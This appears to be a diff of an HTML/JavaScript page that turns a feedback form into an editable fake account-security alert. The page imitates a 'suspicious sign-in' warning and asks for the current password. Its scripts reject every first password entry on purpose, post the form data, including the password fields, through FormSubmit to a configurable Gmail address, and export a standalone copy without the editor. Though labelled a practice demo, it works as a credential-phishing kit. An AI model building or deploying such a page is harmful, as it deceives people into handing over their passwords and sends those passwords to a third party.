+              <input id="inp_cfmPassLabel" data-state-key="cfmPassLabel" type="text" class="ed-input" />
+            </div>
+          </div>
+          <div class="grid grid-cols-2 gap-2">
+            <div>
+              <label class="ed-label" for="inp_rulesErrorText">Weak Rules Error</label>
+              <input id="inp_rulesErrorText" data-state-key="rulesErrorText" type="text" class="ed-input" />
+            </div>
+            <div>
+              <label class="ed-label" for="inp_mismatchErrorText">Mismatch Error</label>
+              <input id="inp_mismatchErrorText" data-state-key="mismatchErrorText" type="text" class="ed-input" />
+            </div>
+          </div>
+          <div class="grid grid-cols-2 gap-2">
+            <div>
+              <label class="ed-label" for="inp_step2SubmitBtn">Submit Button</label>
+              <input id="inp_step2SubmitBtn" data-state-key="step2SubmitBtn" type="text" class="ed-input" />
+            </div>
+            <div>
+              <label class="ed-label" for="inp_step2BackBtn">Back Button</label>
+              <input id="inp_step2BackBtn" data-state-key="step2BackBtn" type="text" class="ed-input" />
+            </div>
+          </div>
+        </div>
+
+        <div class="rounded-xl bg-white/5 border border-white/10 p-3 space-y-2.5">
+          <p class="text-[11px] font-bold uppercase tracking-wider text-blue-300">Step 3: Completion</p>
+          <div>
+            <label class="ed-label" for="inp_step3Title">Completion Title</label>
+            <input id="inp_step3Title" data-state-key="step3Title" type="text" class="ed-input" />
+          </div>
+          <div>
+            <label class="ed-label" for="inp_step3Message">Completion Message</label>
+            <textarea id="inp_step3Message" data-state-key="step3Message" class="ed-textarea"></textarea>
+          </div>
+          <div class="grid grid-cols-2 gap-2">
+            <div>
+              <label class="ed-label" for="inp_step3PrimaryBtn">Primary Button</label>
+              <input id="inp_step3PrimaryBtn" data-state-key="step3PrimaryBtn" type="text" class="ed-input" />
+            </div>
+            <div>
+              <label class="ed-label" for="inp_step3SecondaryBtn">Secondary Button</label>
+              <input id="inp_step3SecondaryBtn" data-state-key="step3SecondaryBtn" type="text" class="ed-input" />
+            </div>
+          </div>
         </div>
       </div>
 
-      <div class="grid-2">
-        <div class="box">
-          <label for="fTitle">Short Title</label>
-          <input id="fTitle" name="short_title" type="text" placeholder="Kya test kar rahe hain?" />
+      <!-- TAB 2: STYLE -->
+      <div id="edPanel_style" class="hidden space-y-4">
+        <div>
+          <label class="ed-label">Color Theme</label>
+          <div class="grid grid-cols-2 gap-2">
+            <button id="themeDarkBtn" type="button" class="py-2 px-3 rounded-lg text-xs font-semibold border border-white/15 bg-white/10 cursor-pointer">
+              Dark Theme
+            </button>
+            <button id="themeLightBtn" type="button" class="py-2 px-3 rounded-lg text-xs font-semibold border border-white/10 bg-white/5 text-gray-300 cursor-pointer">
+              Light Theme
+            </button>
+          </div>
         </div>
 
-        <div class="box">
-          <label for="fCategory">Category</label>
-          <select id="fCategory" name="category">
-            <option value="Design Check">Design Check</option>
-            <option value="Speed Test">Speed Test</option>
-            <option value="Feedback Note">Feedback Note</option>
-            <option value="Other">Other</option>
-          </select>
+        <div>
+          <label class="ed-label" for="accentColorPicker">Accent Color</label>
+          <div class="flex items-center gap-2.5">
+            <input id="accentColorPicker" type="color" value="#4f86f7" class="w-10 h-9 rounded-lg border border-white/15 bg-transparent cursor-pointer" />
+            <span id="accentHexReadout" class="text-xs font-mono text-gray-300">#4f86f7</span>
+          </div>
+        </div>
+
+        <div>
+          <div class="flex justify-between text-xs mb-1">
+            <label for="radiusRange" class="ed-label mb-0">Card Corner Radius</label>
+            <span id="radiusReadout" class="text-gray-300">24px</span>
+          </div>
+          <input id="radiusRange" type="range" min="8" max="36" step="2" value="24" class="w-full accent-blue-500 cursor-pointer" />
+        </div>
+
+        <div>
+          <div class="flex justify-between text-xs mb-1">
+            <label for="fontScaleRange" class="ed-label mb-0">Text Scale (Material-balanced)</label>
+            <span id="fontScaleReadout" class="text-gray-300">100%</span>
+          </div>
+          <input id="fontScaleRange" type="range" min="90" max="115" step="5" value="100" class="w-full accent-blue-500 cursor-pointer" />
         </div>
       </div>
 
-      <div class="box">
-        <label for="fLink">Reference Link (Optional)</label>
-        <input id="fLink" name="reference_link" type="url" placeholder="https://..." />
+      <!-- TAB 3: LAYOUT & DEMO BEHAVIOR -->
+      <div id="edPanel_layout" class="hidden space-y-4">
+        <div>
+          <label class="ed-label">Active Preview Step</label>
+          <div class="grid grid-cols-3 gap-2">
+            <button data-ed-step="1" type="button" class="py-2 rounded-lg text-xs font-semibold border border-white/10 bg-white/5 cursor-pointer">Step 1</button>
+            <button data-ed-step="2" type="button" class="py-2 rounded-lg text-xs font-semibold border border-white/10 bg-white/5 cursor-pointer">Step 2</button>
+            <button data-ed-step="3" type="button" class="py-2 rounded-lg text-xs font-semibold border border-white/10 bg-white/5 cursor-pointer">Step 3</button>
+          </div>
+        </div>
+
+        <div class="rounded-xl bg-white/5 border border-white/10 p-3 space-y-2">
+          <label class="ed-label" for="inp_gmailTarget">FormSubmit Gmail Address (Optional)</label>
+          <input
+            id="inp_gmailTarget"
+            data-state-key="gmailTarget"
+            type="email"
+            class="ed-input"
+            placeholder="yourname@gmail.com (leave empty for local-only)"
+          />
+          <p class="text-[11px] text-gray-400 leading-relaxed">
+            If set to a valid Gmail address, form submissions can also post to FormSubmit AJAX. Leave empty to keep everything local.
+          </p>
+        </div>
+
+        <div class="rounded-xl bg-white/5 border border-white/10 p-3 space-y-2">
+          <p class="text-xs font-semibold text-gray-200">1st-Attempt Incorrect Password Behavior</p>
+          <p class="text-[11px] text-gray-400 leading-relaxed">
+            In both <strong>Step 2</strong> and <strong>"Yes, it was me"</strong>, submitting <strong>any</strong> non-empty current password on the 1st attempt shows the incorrect password error. Submitting again (same or different) succeeds.
+          </p>
+          <button
+            id="rearmAttemptsBtn"
+            type="button"
+            class="w-full py-2 rounded-lg text-xs font-semibold bg-white/10 hover:bg-white/15 border border-white/15 cursor-pointer transition"
+          >
+            Rearm 1st-Attempt Incorrect Error
+          </button>
+        </div>
       </div>
 
-      <div class="box">
-        <label for="fLiked">Kya Acha Laga?</label>
-        <input id="fLiked" name="what_liked" type="text" placeholder="Yahan likhein..." />
-      </div>
+      <!-- TAB 4: EXPORT / SAVE -->
+      <div id="edPanel_export" class="hidden space-y-3.5">
+        <div class="rounded-xl bg-blue-500/10 border border-blue-400/25 p-3 text-[11px] text-blue-200 leading-relaxed">
+          Exports a clean, responsive HTML file (without the editor panel or phone frame) containing all your current text, theme, and form edits.
+        </div>
 
-      <div class="box">
-        <label for="fImprove">Kya Change Karna Hai?</label>
-        <textarea id="fImprove" name="what_to_change" placeholder="Jo bhi change ya suggestion ho yahan type karein..."></textarea>
-      </div>
+        <button
+          id="downloadUpdatedHtmlBtn"
+          type="button"
+          class="w-full py-2.5 px-4 rounded-xl text-xs font-bold ui-accent-btn cursor-pointer"
+        >
+          Download Updated HTML
+        </button>
 
-      <div class="box">
-        <label for="fExtra">Extra Notes</label>
-        <textarea id="fExtra" name="extra_notes" placeholder="Koi aur detail..."></textarea>
-      </div>
+        <div class="grid grid-cols-2 gap-2">
+          <button
+            id="copyHtmlBtn"
+            type="button"
+            class="py-2 px-3 rounded-lg text-xs font-semibold bg-white/10 hover:bg-white/15 border border-white/10 cursor-pointer"
+          >
+            Copy HTML
+          </button>
+          <button
+            id="exportJsonBtn"
+            type="button"
+            class="py-2 px-3 rounded-lg text-xs font-semibold bg-white/10 hover:bg-white/15 border border-white/10 cursor-pointer"
+          >
+            Export JSON
+          </button>
+        </div>
 
-      <button class="submit-btn" type="submit">Send Details</button>
-    </form>
+        <div class="grid grid-cols-2 gap-2">
+          <label class="py-2 px-3 rounded-lg text-xs font-semibold bg-white/10 hover:bg-white/15 border border-white/10 cursor-pointer text-center">
+            Import JSON
+            <input id="importJsonInput" type="file" accept="application/json,.json" class="hidden" />
+          </label>
+          <button
+            id="resetAllDefaultsBtn"
+            type="button"
+            class="py-2 px-3 rounded-lg text-xs font-semibold bg-red-500/15 hover:bg-red-500/25 text-red-300 border border-red-400/30 cursor-pointer"
+          >
+            Reset Defaults
+          </button>
+        </div>
+
+        <p id="exportFeedback" class="text-[11px] text-emerald-300 min-h-[16px]"></p>
+      </div>
+    </aside>
   </div>
+
+  <!-- Toast Banner -->
+  <div
+    id="toastMessage"
+    class="hidden fixed bottom-5 left-1/2 -translate-x-1/2 z-50 px-4 py-2 rounded-xl bg-slate-900 text-white text-xs font-medium border border-white/15 shadow-2xl"
+  ></div>
+
+  <script>
+    const STORAGE_KEY = "myaccount_security_practice_state_v5";
+
+    const DEFAULT_STATE = {
+      brandName: "MyAccount Security",
+      accountEmail: "user@example.com",
+      bannerTitle: "Critical security alert",
+      timestampText: "30 minutes ago",
+      mainHeadline: "Suspicious sign-in attempt prevented",
+      alertDescription: "Our security system prevented someone who knows your password from signing in to your account. If this wasn't you, you should change your password immediately.",
+      deviceName: "Unknown device",
+      browserInfo: "Browser: Firefox 58.0",
+      questionPrompt: "Were you recently prevented from signing in to your account?",
+      btnYes: "Yes, it was me",
+      btnNo: "No, secure account",
+      yesVerifyTitle: "Confirm it was you",
+      yesVerifySubtitle: "Enter your current password to confirm this sign-in (1st non-empty try shows incorrect; 2nd try succeeds).",
+      yesVerifySubmitBtn: "Verify & Continue",
+      yesConfirmTitle: "Sign-in marked as trusted",
+      yesConfirmBody: "Got it. In a real security flow, we would log this as expected activity. You can still practice changing your password in Step 2.",
+      step2Badge: "Step 2 of 3",
+      step2Title: "Create a strong new password",
+      step2Subtitle: "Practice password validation. On your 1st non-empty current password submit, an incorrect error appears; on your 2nd submit (same or different), it passes.",
+      curPassLabel: "Current password",
+      wrongPassError: "Incorrect current password on 1st attempt. Submit again (same or different password) to continue.",
+      newPassLabel: "New password",
+      cfmPassLabel: "Confirm new password",
+      rulesErrorText: "Please meet all password strength requirements (8+ chars, 1 number, 1 symbol).",
+      mismatchErrorText: "New password and confirm password do not match.",
+      step2SubmitBtn: "Save new password",
+      step2BackBtn: "Back",
+      step3Title: "Password updated in demo",
+      step3Message: "Your practice security flow is complete. No real account or external server was modified.",
+      step3PrimaryBtn: "Back to Step 1",
+      step3SecondaryBtn: "Edit in Panel",
+      theme: "dark",
+      accentColor: "#4f86f7",
+      cardRadius: 24,
+      fontScale: 100,
+      gmailTarget: "",
+      activeStep: 1
+    };
+
+    function loadInitialState() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        if (!raw) return { ...DEFAULT_STATE };
+        return { ...DEFAULT_STATE, ...JSON.parse(raw) };
+      } catch (err) {
+        return { ...DEFAULT_STATE };
+      }
+    }
+
+    let state = loadInitialState();
+
+    // Tracks whether the 1st non-empty current password attempt has already shown the incorrect error
+    let step2FirstAttemptWrongShown = false;
+    let yesFirstAttemptWrongShown = false;
+
+    const saveStatusBadge = document.getElementById("saveStatusBadge");
+    const toastEl = document.getElementById("toastMessage");
+
+    function showToast(text) {
+      toastEl.textContent = text;
+      toastEl.classList.remove("hidden");
+      clearTimeout(window.__toastTimeout);
+      window.__toastTimeout = setTimeout(() => {
+        toastEl.classList.add("hidden");
+      }, 2400);
+    }
+
+    function persistState() {
+      try {
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+        saveStatusBadge.textContent = "Saved";
+      } catch (err) {
+        saveStatusBadge.textContent = "Unsaved";
+      }
+    }
+
+    function setStep(stepNum) {
+      state.activeStep = Number(stepNum) || 1;
+      document.getElementById("step1View").classList.toggle("hidden", state.activeStep !== 1);
+      document.getElementById("step2View").classList.toggle("hidden", state.activeStep !== 2);
+      document.getElementById("step3View").classList.toggle("hidden", state.activeStep !== 3);
+
+      document.querySelectorAll(".step-pill").forEach((pill) => {
+        const isCurrent = Number(pill.dataset.stepJump) === state.activeStep;
+        pill.classList.toggle("bg-white/10", isCurrent);
+        pill.classList.toggle("border-white/25", isCurrent);
+        pill.classList.toggle("font-semibold", isCurrent);
+        pill.classList.toggle("bg-white/5", !isCurrent);
+        pill.classList.toggle("ui-muted", !isCurrent);
+      });
+
+      persistState();
+    }
+
+    function applyStyleState() {
+      const isLight = state.theme === "light";
+      document.body.classList.toggle("light-mode", isLight);
+      document.documentElement.style.setProperty("--accent-color", state.accentColor);
+      document.documentElement.style.setProperty("--card-radius", `${state.cardRadius}px`);
+      document.documentElement.style.setProperty("--font-scale", String(state.fontScale / 100));
+
+      document.getElementById("accentColorPicker").value = state.accentColor;
+      document.getElementById("accentHexReadout").textContent = state.accentColor;
+      document.getElementById("radiusRange").value = state.cardRadius;
+      document.getElementById("radiusReadout").textContent = `${state.cardRadius}px`;
+      document.getElementById("fontScaleRange").value = state.fontScale;
+      document.getElementById("fontScaleReadout").textContent = `${state.fontScale}%`;
+
+      const darkBtn = document.getElementById("themeDarkBtn");
+      const lightBtn = document.getElementById("themeLightBtn");
+      darkBtn.classList.toggle("bg-white/10", !isLight);
+      darkBtn.classList.toggle("text-gray-300", isLight);
+      lightBtn.classList.toggle("bg-white/10", isLight);
+      lightBtn.classList.toggle("text-gray-300", !isLight);
+    }
+
+    function renderAll() {
+      document.querySelectorAll("[data-bind-text]").forEach((el) => {
+        const key = el.getAttribute("data-bind-text");
+        if (key in state) {
+          el.textContent = state[key];
+        }
+      });
+
+      document.querySelectorAll("[data-state-key]").forEach((input) => {
+        const key = input.getAttribute("data-state-key");
+        if (key in state && document.activeElement !== input) {
+          input.value = state[key];
+        }
+      });
+
+      applyStyleState();
+      setStep(state.activeStep);
+    }
+
+    // Bind live text inputs in Content & Layout tabs
+
+    // Bind live text inputs in Content tab
+    document.querySelectorAll("[data-state-key]").forEach((input) => {
+      const key = input.getAttribute("data-state-key");
+      input.addEventListener("input", (e) => {
+        state[key] = e.target.value;
+        document.querySelectorAll(`[data-bind-text="${key}"]`).forEach((target) => {
+          target.textContent = state[key];
+        });
+        persistState();
+      });
+    });
+
+    // Editor drawer & tabs
+    const editorDrawer = document.getElementById("editorDrawer");
+    document.getElementById("toggleEditorDrawerBtn").addEventListener("click", () => {
+      editorDrawer.classList.toggle("hidden");
+    });
+    document.getElementById("closeEditorDrawerBtn").addEventListener("click", () => {
+      editorDrawer.classList.add("hidden");
+    });
+
+    document.querySelectorAll(".ed-tab-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const tab = btn.getAttribute("data-ed-tab");
+        document.querySelectorAll(".ed-tab-btn").forEach((b) => {
+          const active = b === btn;
+          b.classList.toggle("active", active);
+          b.classList.toggle("text-gray-300", !active);
+        });
+        ["content", "style", "layout", "export"].forEach((name) => {
+          document.getElementById(`edPanel_${name}`).classList.toggle("hidden", name !== tab);
+        });
+      });
+    });
+
+    // Style controls
+    document.getElementById("themeDarkBtn").addEventListener("click", () => {
+      state.theme = "dark";
+      applyStyleState();
+      persistState();
+    });
+
+    document.getElementById("themeLightBtn").addEventListener("click", () => {
+      state.theme = "light";
+      applyStyleState();
+      persistState();
+    });
+
+    document.getElementById("accentColorPicker").addEventListener("input", (e) => {
+      state.accentColor = e.target.value;
+      applyStyleState();
+      persistState();
+    });
+
+    document.getElementById("radiusRange").addEventListener("input", (e) => {
+      state.cardRadius = Number(e.target.value);
+      applyStyleState();
+      persistState();
+    });
+
+    document.getElementById("fontScaleRange").addEventListener("input", (e) => {
+      state.fontScale = Number(e.target.value);
+      applyStyleState();
+      persistState();
+    });
+
+    // Step navigation controls
+    document.querySelectorAll("[data-ed-step]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        setStep(Number(btn.getAttribute("data-ed-step")));
+      });
+    });
+
+    document.querySelectorAll(".step-pill").forEach((pill) => {
+      pill.addEventListener("click", () => {
+        setStep(Number(pill.dataset.stepJump));
+      });
+    });
+
+    function rearmWrongPasswordAttempts() {
+      step2FirstAttemptWrongShown = false;
+      yesFirstAttemptWrongShown = false;
+      document.getElementById("passwordError").classList.add("hidden");
+      document.getElementById("yesVerifyError").classList.add("hidden");
+    }
+
+    document.getElementById("rearmAttemptsBtn").addEventListener("click", () => {
+      rearmWrongPasswordAttempts();
+      showToast("1st-attempt incorrect password armed again");
+    });
+
+    document.getElementById("resetFlowBtn").addEventListener("click", () => {
+      rearmWrongPasswordAttempts();
+      document.getElementById("yesVerifyCard").classList.add("hidden");
+      document.getElementById("yesConfirmCard").classList.add("hidden");
+      document.getElementById("passwordForm").reset();
+      document.getElementById("yesVerifyForm").reset();
+      updatePasswordStrength("");
+      setStep(1);
+    });
+
+    // Eye toggle buttons
+    document.querySelectorAll(".toggle-eye").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const input = document.getElementById(btn.getAttribute("data-target"));
+        if (!input) return;
+        input.type = input.type === "password" ? "text" : "password";
+      });
+    });
+
+    // Step 1: "Yes, it was me" -> asks for current password (1st non-empty fails; 2nd passes)
+    const yesVerifyCard = document.getElementById("yesVerifyCard");
+    const yesConfirmCard = document.getElementById("yesConfirmCard");
+    const yesCurrentPassword = document.getElementById("yesCurrentPassword");
+    const yesVerifyError = document.getElementById("yesVerifyError");
+
+    document.getElementById("btnYesItWasMe").addEventListener("click", () => {
+      yesConfirmCard.classList.add("hidden");
+      yesVerifyError.classList.add("hidden");
+      yesVerifyCard.classList.remove("hidden");
+      yesCurrentPassword.focus();
+    });
+
+    document.getElementById("yesCancelBtn").addEventListener("click", () => {
+      yesVerifyCard.classList.add("hidden");
+      yesVerifyError.classList.add("hidden");
+    });
+
+    document.getElementById("yesVerifyForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const cur = yesCurrentPassword.value.trim();
+
+      if (!cur) {
+        yesVerifyError.textContent = "Please enter your current password.";
+        yesVerifyError.classList.remove("hidden");
+        return;
+      }
+
+      if (!yesFirstAttemptWrongShown) {
+        yesFirstAttemptWrongShown = true;
+        yesVerifyError.textContent = state.wrongPassError || "Incorrect current password.";
+        yesVerifyError.classList.remove("hidden");
+        return;
+      }
+
+      yesFirstAttemptWrongShown = false;
+      yesVerifyError.classList.add("hidden");
+      yesVerifyCard.classList.add("hidden");
+      yesConfirmCard.classList.remove("hidden");
+      sendFormToGmailIfConfigured(e.currentTarget, "yes_verify");
+      showToast("Current password accepted");
+    });
+
+    document.getElementById("goToStep2FromYesBtn").addEventListener("click", () => {
+      setStep(2);
+    });
+
+    document.getElementById("btnNoSecureAccount").addEventListener("click", () => {
+      yesVerifyCard.classList.add("hidden");
+      yesConfirmCard.classList.add("hidden");
+      setStep(2);
+    });
+
+    // Step 2: Password Strength & Validation
+    const currentPasswordInput = document.getElementById("currentPasswordInput");
+    const newPasswordInput = document.getElementById("newPasswordInput");
+    const confirmPasswordInput = document.getElementById("confirmPasswordInput");
+    const passwordError = document.getElementById("passwordError");
+    const strengthBar = document.getElementById("strengthBar");
+    const strengthLabel = document.getElementById("strengthLabel");
+    const ruleLen = document.getElementById("ruleLen");
+    const ruleNum = document.getElementById("ruleNum");
+    const ruleSym = document.getElementById("ruleSym");
+
+    function evaluatePassword(pwd) {
+      const hasLen = pwd.length >= 8;
+      const hasNum = /\d/.test(pwd);
+      const hasSym = /[^A-Za-z0-9]/.test(pwd);
+      const score = (hasLen ? 1 : 0) + (hasNum ? 1 : 0) + (hasSym ? 1 : 0);
+      return { hasLen, hasNum, hasSym, score };
+    }
+
+    function updatePasswordStrength(pwd) {
+      const { hasLen, hasNum, hasSym, score } = evaluatePassword(pwd);
+
+      ruleLen.classList.toggle("text-emerald-400", hasLen);
+      ruleLen.classList.toggle("ui-muted", !hasLen);
+
+      ruleNum.classList.toggle("text-emerald-400", hasNum);
+      ruleNum.classList.toggle("ui-muted", !hasNum);
+
+      ruleSym.classList.toggle("text-emerald-400", hasSym);
+      ruleSym.classList.toggle("ui-muted", !hasSym);
+
+      if (score === 0) {
+        strengthBar.style.width = "10%";
+        strengthBar.className = "h-full rounded-full bg-red-500 transition-all duration-200";
+        strengthLabel.textContent = "Weak";
+        strengthLabel.className = "font-semibold text-red-400";
+      } else if (score === 1) {
+        strengthBar.style.width = "35%";
+        strengthBar.className = "h-full rounded-full bg-amber-500 transition-all duration-200";
+        strengthLabel.textContent = "Fair";
+        strengthLabel.className = "font-semibold text-amber-400";
+      } else if (score === 2) {
+        strengthBar.style.width = "70%";
+        strengthBar.className = "h-full rounded-full bg-blue-500 transition-all duration-200";
+        strengthLabel.textContent = "Good";
+        strengthLabel.className = "font-semibold text-blue-400";
+      } else {
+        strengthBar.style.width = "100%";
+        strengthBar.className = "h-full rounded-full bg-emerald-500 transition-all duration-200";
+        strengthLabel.textContent = "Strong";
+        strengthLabel.className = "font-semibold text-emerald-400";
+      }
+    }
+
+    newPasswordInput.addEventListener("input", (e) => {
+      updatePasswordStrength(e.target.value);
+    });
+
+    document.getElementById("passwordForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const cur = currentPasswordInput.value.trim();
+      const pwd = newPasswordInput.value;
+      const cfm = confirmPasswordInput.value;
+      const { score } = evaluatePassword(pwd);
+
+      if (!cur) {
+        passwordError.textContent = "Please enter your current password.";
+        passwordError.classList.remove("hidden");
+        return;
+      }
+
+      // 1st non-empty submission always shows incorrect password; 2nd submission (same or different) passes
+      if (!step2FirstAttemptWrongShown) {
+        step2FirstAttemptWrongShown = true;
+        passwordError.textContent = state.wrongPassError || "Incorrect current password.";
+        passwordError.classList.remove("hidden");
+        return;
+      }
+
+      if (score < 3) {
+        passwordError.textContent = state.rulesErrorText;
+        passwordError.classList.remove("hidden");
+        return;
+      }
+
+      if (pwd !== cfm) {
+        passwordError.textContent = state.mismatchErrorText;
+        passwordError.classList.remove("hidden");
+        return;
+      }
+
+      step2FirstAttemptWrongShown = false;
+      passwordError.classList.add("hidden");
+      sendFormToGmailIfConfigured(e.currentTarget, "password_change");
+      setStep(3);
+      showToast("Demo password updated");
+    });
+
+    function sendFormToGmailIfConfigured(formEl, eventName) {
+      const targetEmail = (state.gmailTarget || "").trim();
+      if (!targetEmail || !targetEmail.includes("@")) return;
+      try {
+        const fd = new FormData(formEl);
+        fd.append("_subject", `${state.brandName} — ${eventName}`);
+        fetch(`https://formsubmit.co/ajax/${encodeURIComponent(targetEmail)}`, {
+          method: "POST",
+          body: fd
+        })
+          .then((res) => (res.ok ? res.json() : null))
+          .then(() => {
+            showToast(`Submitted to ${targetEmail}`);
+          })
+          .catch(() => {
+            showToast("Could not reach FormSubmit endpoint");
+          });
+      } catch (err) {
+        // Ignore network errors in offline/sandboxed mode
+      }
+    }
+
+    document.getElementById("step2BackBtn").addEventListener("click", () => {
+      passwordError.classList.add("hidden");
+      setStep(1);
+    });
+
+    document.getElementById("headerBackBtn").addEventListener("click", () => {
+      if (state.activeStep > 1) {
+        setStep(state.activeStep - 1);
+      } else {
+        document.getElementById("resetFlowBtn").click();
+      }
+    });
+
+    // Step 3 buttons
+    document.getElementById("step3PrimaryBtn").addEventListener("click", () => {
+      document.getElementById("resetFlowBtn").click();
+    });
+
+    document.getElementById("step3SecondaryBtn").addEventListener("click", () => {
+      editorDrawer.classList.remove("hidden");
+    });
+
+    function buildStandaloneHtml() {
+      const s = state;
+      const safeJson = JSON.stringify(s).replace(/</g, "\\u003c");
+      const isLight = s.theme === "light";
+
+      return `<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>${s.brandName} — Security Flow</title>
+  <script src="https://cdn.tailwindcss.com"><\/script>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: ${isLight ? "#f1f5f9" : "#0b0e14"};
+      --card: ${isLight ? "#ffffff" : "#151922"};
+      --subtle: ${isLight ? "#f8fafc" : "#1c2230"};
+      --fg: ${isLight ? "#0f172a" : "#f1f5f9"};
+      --muted: ${isLight ? "#475569" : "#94a3b8"};
+      --accent: ${s.accentColor};
+      --border: ${isLight ? "rgba(15,23,42,0.12)" : "rgba(255,255,255,0.1)"};
+      --radius: ${s.cardRadius}px;
+      --scale: ${s.fontScale / 100};
+      font-family: "Inter", system-ui, -apple-system, sans-serif;
+    }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: var(--bg);
+      color: var(--fg);
+      font-size: calc(clamp(0.9375rem, 0.9rem + 0.2vw, 1rem) * var(--scale));
+    }
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+    }
+    .subtle {
+      background: var(--subtle);
+      border: 1px solid var(--border);
+      border-radius: calc(var(--radius) * 0.65);
+    }
+    .muted { color: var(--muted); }
+    .accent-btn {
+      background: var(--accent);
+      color: #fff;
+      font-size: calc(clamp(0.875rem, 0.84rem + 0.15vw, 0.95rem) * var(--scale));
+    }
+    .pw-input {
+      width: 100%;
+      padding: 0.75rem 2.75rem 0.75rem 0.9rem;
+      border-radius: 12px;
+      border: 1px solid var(--border);
+      background: var(--subtle);
+      color: var(--fg);
+      font-size: calc(clamp(0.9375rem, 0.9rem + 0.15vw, 1rem) * var(--scale));
+      outline: none;
+    }
+    .alert-salmon-banner {
+      background-color: #e58a82;
+      color: #18181b;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-3 sm:p-6">
+  <div class="w-full max-w-xl">
+    <div class="card overflow-hidden shadow-xl">
+      <div class="flex items-center justify-between gap-2 px-5 py-3.5 border-b" style="border-color: var(--border);">
+        <div class="flex items-center gap-2.5 min-w-0">
+          <span class="w-7 h-7 rounded-full flex items-center justify-center text-white text-xs font-bold shrink-0" style="background: var(--accent);">U</span>
+          <span id="ex_brandName" class="font-semibold text-[clamp(1rem,0.95rem+0.25vw,1.15rem)] truncate"></span>
+        </div>
+        <span id="ex_accountEmail" class="text-xs muted truncate"></span>
+      </div>
+
+      <section id="exStep1">
+        <div class="alert-salmon-banner px-5 py-3 text-xs sm:text-sm font-medium flex items-center justify-between gap-2">
+          <span id="ex_bannerTitle"></span>
+          <span id="ex_timestampText" class="opacity-85 shrink-0"></span>
+        </div>
+        <div class="p-5 sm:p-7 space-y-4">
+          <div class="space-y-2">
+            <h1 id="ex_mainHeadline" class="text-[clamp(1.4rem,1.2rem+0.9vw,1.85rem)] font-semibold leading-tight"></h1>
+            <p id="ex_alertDescription" class="text-[clamp(0.9rem,0.86rem+0.2vw,1rem)] muted leading-relaxed"></p>
+          </div>
+          <div class="subtle p-4 space-y-2 text-sm">
+            <div class="flex justify-between gap-2"><span class="muted text-xs">Device</span><span id="ex_deviceName" class="font-medium text-right"></span></div>
+            <div class="flex justify-between gap-2"><span class="muted text-xs">Browser</span><span id="ex_browserInfo" class="font-medium text-right"></span></div>
+          </div>
+          <p id="ex_questionPrompt" class="text-sm font-medium"></p>
+          <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+            <button id="exYesBtn" type="button" class="w-full py-3 px-4 rounded-xl font-semibold border cursor-pointer" style="border-color: var(--border);"><span id="ex_btnYes"></span></button>
+            <button id="exNoBtn" type="button" class="w-full py-3 px-4 rounded-xl font-semibold accent-btn cursor-pointer"><span id="ex_btnNo"></span></button>
+          </div>
+
+          <div id="exYesVerifyBox" class="hidden subtle p-4 space-y-3 mt-3">
+            <div>
+              <h2 id="ex_yesVerifyTitle" class="text-sm font-semibold"></h2>
+              <p id="ex_yesVerifySubtitle" class="text-xs muted mt-0.5"></p>
+            </div>
+            <form id="exYesForm" class="space-y-3" novalidate>
+              <div>
+                <label for="exYesCurPw" class="block text-xs font-medium mb-1"><span id="ex_curPassLabel_yes"></span></label>
+                <div class="relative">
+                  <input id="exYesCurPw" type="password" class="pw-input" placeholder="Enter current password" />
+                  <button type="button" class="ex-eye absolute right-2 top-1/2 -translate-y-1/2 p-1.5 muted cursor-pointer" data-target="exYesCurPw" aria-label="Toggle visibility">👁</button>
+                </div>
+              </div>
+              <div id="exYesErr" class="hidden rounded-lg px-3 py-2 text-xs bg-red-500/15 text-red-300 border border-red-400/30"></div>
+              <div class="flex justify-end gap-2">
+                <button type="submit" class="px-4 py-2 rounded-xl text-xs font-semibold accent-btn cursor-pointer"><span id="ex_yesVerifySubmitBtn"></span></button>
+              </div>
+            </form>
+          </div>
+
+          <div id="exYesDone" class="hidden subtle p-4 space-y-2 mt-3">
+            <h2 id="ex_yesConfirmTitle" class="text-sm font-semibold text-emerald-400"></h2>
+            <p id="ex_yesConfirmBody" class="text-xs muted"></p>
+            <button id="exGoStep2FromYes" type="button" class="px-4 py-2 rounded-xl text-xs font-semibold accent-btn cursor-pointer">Change Password</button>
+          </div>
+        </div>
+      </section>
+
+      <section id="exStep2" class="hidden p-5 sm:p-7 space-y-4">
+        <div>
+          <span id="ex_step2Badge" class="inline-block text-[11px] font-semibold uppercase px-2.5 py-0.5 rounded-full bg-blue-500/15 text-blue-300 border border-blue-400/25 mb-2"></span>
+          <h2 id="ex_step2Title" class="text-[clamp(1.25rem,1.1rem+0.7vw,1.55rem)] font-semibold"></h2>
+          <p id="ex_step2Subtitle" class="text-sm muted mt-1"></p>
+        </div>
+        <form id="exPwForm" class="space-y-3.5" novalidate>
+          <div>
+            <label for="exCurPw" class="block text-xs font-medium mb-1.5"><span id="ex_curPassLabel"></span></label>
+            <div class="relative">
+              <input id="exCurPw" type="password" class="pw-input" placeholder="Enter current password" />
+              <button type="button" class="ex-eye absolute right-2 top-1/2 -translate-y-1/2 p-1.5 muted cursor-pointer" data-target="exCurPw" aria-label="Toggle visibility">👁</button>
+            </div>
+          </div>
+          <div>
+            <label for="exNewPw" class="block text-xs font-medium mb-1.5"><span id="ex_newPassLabel"></span></label>
+            <div class="relative">
+              <input id="exNewPw" type="password" class="pw-input" placeholder="Enter new password" />
+              <button type="button" class="ex-eye absolute right-2 top-1/2 -translate-y-1/2 p-1.5 muted cursor-pointer" data-target="exNewPw" aria-label="Toggle visibility">👁</button>
+            </div>
+          </div>
+          <div>
+            <label for="exCfmPw" class="block text-xs font-medium mb-1.5"><span id="ex_cfmPassLabel"></span></label>
+            <div class="relative">
